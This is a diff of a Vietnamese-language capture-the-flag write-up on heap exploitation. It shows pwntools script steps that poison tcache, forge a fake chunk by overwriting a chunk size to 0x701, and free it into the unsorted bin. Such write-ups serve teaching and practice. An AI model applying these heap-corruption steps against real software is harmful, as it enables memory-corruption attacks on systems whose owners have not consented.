@@ -174,11 +174,10 @@ Trong tcache bins lúc này:
 
 <img width="907" height="641" alt="image" src="https://github.com/user-attachments/assets/7e62fc1d-758e-4489-88b2-af4546b62f4c" />
 
-Địa chỉ mà ta muốn ghi đè đã được đưa vào danh sách. Nếu địa chỉ này được đưa malloc dùng tạo tài khoản thì ta có khả năng chi phối toàn bộ vùng màu đỏ (username->call_minnutes).
+Địa chỉ mà ta muốn ghi đè đã được đưa vào danh sách. Nếu địa chỉ này được đưa malloc dùng tạo tài khoản thì ta có khả năng chi phối toàn bộ vùng màu đỏ, bao gồm cả chunk size.
 Bây giờ tạo tài khoản để ghi đè chunk size.
 
 - Script:
-- 
 Malloc lần 1 đẩy chunk đầu trong tcache bins ra :
 ```py
 p.sendlineafter(b'choice:',b'1')     
@@ -189,7 +188,7 @@ p.sendlineafter(b'balance:',b'9')
 p.sendlineafter(b'(MB):',b'9')
 p.sendlineafter(b'minutes:',b'9')
 ```
-Malloc lần 2 để tạo fake chunk:
+Malloc lần 2 để tạo fake chunk, chỉ ghi đè chunk size và giữ lại các dữ liệu khác để tránh lỗi:
 ```py
 p.sendlineafter(b'choice:',b'1')
 p.sendafter(b'username:',b'a')
@@ -199,7 +198,15 @@ p.sendlineafter(b'balance:',f'{heap_leak}'.encode())
 p.sendlineafter(b'(MB):',f'{0x701}'.encode())
 p.sendlineafter(b'minutes:',f'{name1}'.encode())
 ```
+Bây giờ thì chunk size đã bị ghi đè thành 0x701:
 
+<img width="672" height="322" alt="image" src="https://github.com/user-attachments/assets/d719cbda-562b-4b84-8320-4f2699ab703b" />
+
+Khi free thì nó sẽ được đưa vào unsorted bins
+
+```py
+p.sendlineafter(b'choice:',b'8')
+```
 <br>
 
 <img width="927" height="252" alt="image5" src="https://github.com/user-attachments/assets/fd0576b8-386d-46d1-8049-63166f6d6755" />
